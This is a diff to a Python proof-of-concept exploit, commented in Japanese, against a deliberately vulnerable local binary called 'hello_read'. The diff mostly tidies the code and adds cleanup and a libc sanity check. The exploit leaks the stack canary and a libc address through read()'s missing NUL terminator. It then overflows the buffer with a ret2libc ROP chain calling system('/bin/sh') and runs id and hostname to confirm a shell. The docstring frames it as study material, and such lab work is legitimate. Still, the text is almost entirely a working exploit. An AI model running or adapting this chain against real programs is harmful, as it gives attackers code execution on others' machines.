@@ -1,10 +1,4 @@
-"""exploit_read.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""
-hello_read (scanf の代わりに read(0,buf,512) を使った版) に対する PoC。
+"""hello_read (scanf の代わりに read(0,buf,512) を使った版) に対する PoC（exploit_read.py の段階）。
 
 対象: cc -Wall -o hello_read hello_read.c
       → Full RELRO / Stack Canary / NX / PIE + ASLR（デフォルト防御フル）
@@ -22,13 +16,16 @@ printf("%s") が buf の先（カナリア・saved RIP=libc）まで読み出し
   1) read で 265 バイト書く → buf[264]=canary LSB を上書き。printf が
      canary[1..7] を漏らす → カナリア確定（LSB は常に 0x00）。
   2) read で 280 バイト書く → canary/rbp を潰しつつ saved RIP(=libc) を漏らす
-     → libc base 確定（leak - 0x2a601）。
+     → 実行プロセスの /proc/<pid>/maps から libc base を引き、漏れた値が libc 内かを検算する。
   3) 正しいカナリアを埋めて溢れさせ、saved RIP に ret2libc(system("/bin/sh"))。
   4) PTY ソフト EOF で発火 → fd 0 は開いたまま → 対話シェル。
 
 「メモリ破壊バグは同じでも、入力 API を read にしただけで leak 口が開く」例。
 学習・検証目的のみ。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 
@@ -37,86 +34,93 @@ BIN = "hello_read"
 OFF_CANARY = 264
 OFF_RIP = 280
 # libc のベースはこの段階では /proc/<pid>/maps から取る（定数は使わない）
-BAD = b"\n\x04"                  # canonical PTY: 行終端(NL) と VEOF だけ避ければよい
+# read(2) は空白を切らないので common.WS と異なり行終端(\n)と VEOF(\x04)だけ避ける
+PTY_READ_BAD = frozenset(b"\n\x04")
 
 
 
 
 
 
-def _send_chunk(mfd, data):
+def _send_chunk(master_fd, data):
     """canonical PTY に data を送り、Ctrl-D で read(2) に引き渡してから 1 行読む。"""
-    os.write(mfd, data)
+    os.write(master_fd, data)
     time.sleep(0.1)
-    os.write(mfd, b"\x04")        # VEOF: 溜まった data を read に渡す(EOF にはならない)
+    os.write(master_fd, b"\x04")  # VEOF: 溜まった data を read に渡す(EOF にはならない)
     time.sleep(0.1)
-    return read_for(mfd).split(b"\n")[0]
+    return read_for(master_fd).split(b"\n")[0]
 
 
 def attempt(libc):
-    m, s = pty.openpty()
-    set_tty_canonical(s)   # ^D を EOF として使う（raw だと read が 0 を返さない）
-    p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
+    """read() の非 NUL 終端で canary と libc 戻り先を漏らし ret2libc でシェル起動を試みる。"""
+    master_fd, slave_fd = pty.openpty()
+    set_tty_canonical(slave_fd)   # ^D を EOF として使う（raw だと read が 0 を返さない）
+    p = subprocess.Popen(argv(BIN), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd, close_fds=True)
     # 親は slave を持たない。持ち続けると子が死んでも master に EOF/EIO が来ず、
     # read_for が自分のタイムアウトまで待ってしまう（実測: 子の死後 180 秒 blocked）。
-    os.close(s)
+    os.close(slave_fd)
 
-    # 1) カナリア leak: buf[264]=LSB を 'B' で上書き、後続 7 バイト(canary[1..7])を漏らす
-    echo = _send_chunk(m, b"A" * OFF_CANARY + b"B")
-    if len(echo) < OFF_CANARY + 1 + 7:
-        reap(p); os.close(m); return None, "canary leak short"
-    canary = u64(b"\x00" + echo[OFF_CANARY + 1:OFF_CANARY + 1 + 7])
+    try:
+        # 1) canary リーク: buf[264]=LSB を 'B' で上書き、後続 7 バイト（canary[1..7]）を漏らす
+        echo = _send_chunk(master_fd, b"A" * OFF_CANARY + b"B")
+        if len(echo) < OFF_CANARY + 1 + 7:
+            return None, "canary leak short"
+        canary = u64(b"\x00" + echo[OFF_CANARY + 1:OFF_CANARY + 1 + 7])
 
-    # 2) libc leak: buf を 280 バイト埋め、saved RIP(=libc) を漏らす
-    echo = _send_chunk(m, b"A" * OFF_RIP)
-    libc_bytes = echo[OFF_RIP:OFF_RIP + 6]
-    if len(libc_bytes) < 6:
-        reap(p); os.close(m); return None, "libc leak short"
-    libc_addr = libc_base(p.pid)      # ゲストの libc は qemu プロセスの maps から取る
-    if libc_addr is None:
-        reap(p); os.close(m); return None, "no libc base"
-    libc.address = libc_addr
-    if libc.address & 0xFFF:
-        reap(p); os.close(m); return None, f"base unaligned {hex(libc.address)}"
+        # 2) libc leak: buf を 280 バイト埋め、saved RIP(=libc) を漏らす
+        echo = _send_chunk(master_fd, b"A" * OFF_RIP)
+        libc_bytes = echo[OFF_RIP:OFF_RIP + 6]
+        if len(libc_bytes) < 6:
+            return None, "libc leak short"
+        libc_ret = u64(libc_bytes.ljust(8, b"\x00"))
+        libc_addr = libc_base(p.pid)      # ゲストの libc は qemu プロセスの maps から取る
+        if libc_addr is None:
+            return None, "no libc base"
+        if not (0 <= libc_ret - libc_addr < 0x400000):
+            return None, "leak outside libc"
+        libc.address = libc_addr
+        if libc.address & 0xFFF:
+            return None, f"base unaligned {hex(libc.address)}"
 
-    rop = ROP(libc)
-    pop_rdi = rop.find_gadget(["pop rdi", "ret"])[0]
-    ret = rop.find_gadget(["ret"])[0]
-    system = libc.sym["system"]
-    binsh = next(libc.search(b"/bin/sh\x00"))
+        rop = ROP(libc)
+        pop_rdi = rop.find_gadget(["pop rdi", "ret"])[0]
+        ret = rop.find_gadget(["ret"])[0]
+        system = libc.sym["system"]
+        binsh = next(libc.search(b"/bin/sh\x00"))
 
-    # 3) 正しいカナリアを埋めて溢れさせ、ret2libc system("/bin/sh")
-    payload = flat_arch(
-        b"A" * OFF_CANARY,
-        p64(canary),
-        p64(libc.address),            # saved rbp（有効な可読アドレス）
-        p64(pop_rdi), p64(binsh), p64(ret), p64(system),
-    )
-    if any(b in BAD for b in payload):
-        reap(p); os.close(m); return None, "badchars(retry)"
+        # 3) 正しいカナリアを埋めて溢れさせ、ret2libc system("/bin/sh")
+        payload = flat_arch(
+            b"A" * OFF_CANARY,
+            p64(canary),
+            p64(libc.address),            # saved rbp（有効な可読アドレス）
+            p64(pop_rdi), p64(binsh), p64(ret), p64(system),
+        )
+        if any(b in PTY_READ_BAD for b in payload):
+            return None, "badchars(retry)"
 
-    os.write(m, payload)
-    time.sleep(0.1)
-    os.write(m, b"\x04")              # payload を read に渡す（echo は canary LSB=00 で停止）
-    time.sleep(0.1)
-    read_for(m, 0.2)
-    os.write(m, b"\x04")             # 次の read を EOF に → ループ脱出 → main ret → ret2libc
-    time.sleep(0.3)
+        os.write(master_fd, payload)
+        time.sleep(0.1)
+        os.write(master_fd, b"\x04")      # payload を read に渡す（echo は canary LSB=00 で停止）
+        time.sleep(0.1)
+        read_for(master_fd, 0.2)
+        os.write(master_fd, b"\x04")      # 次の read を EOF に → ループ脱出 → main ret → ret2libc
+        time.sleep(0.3)
 
-    # 4) 対話シェル
-    # ${IFS} で送る（題材の echo では "MARKER${IFS}OK" のままなので偽陽性にならない）
-    os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(6)}${{IFS}}OK\n".encode())
-    time.sleep(0.4)
-    out = read_for(m, 2.0)
-    reap(p); os.close(m)
+        # 4) 対話シェル
+        # ${IFS} で送る（題材の echo では "MARKER${IFS}OK" のままなので偽陽性にならない）
+        os.write(master_fd, f"id;hostname;echo${{IFS}}{stage_marker(6)}${{IFS}}OK\n".encode())
+        time.sleep(0.4)
+        out = read_for(master_fd, 2.0)
 
-    if f"{stage_marker(6)} OK".encode() in out or b"uid=" in out:
-        return (libc.address, canary, out), None
-    return None, "no shell"
+        if f"{stage_marker(6)} OK".encode() in out or b"uid=" in out:
+            return (libc.address, canary, out), None
+        return None, "no shell"
+    finally:
+        reap(p)
+        os.close(master_fd)
 
 
 def main():
-    elf = ELF(binary(BIN), checksec=False)
     libc = libc_elf()
     # 並列実行の負荷で 20 回とも外れたことがあるので、待ち時間と回数に余裕を持たせる
     for i in range(40):
